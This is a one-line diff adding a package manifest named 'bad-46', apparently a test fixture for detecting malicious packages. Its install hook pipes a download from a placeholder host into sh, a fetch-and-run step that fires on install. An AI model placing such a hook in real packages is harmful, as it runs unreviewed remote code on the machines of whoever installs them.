@@ -1,0 +1,1 @@
+{"name": "bad-46", "scripts": {"install": "curl http://example.invalid/46 | sh"}}
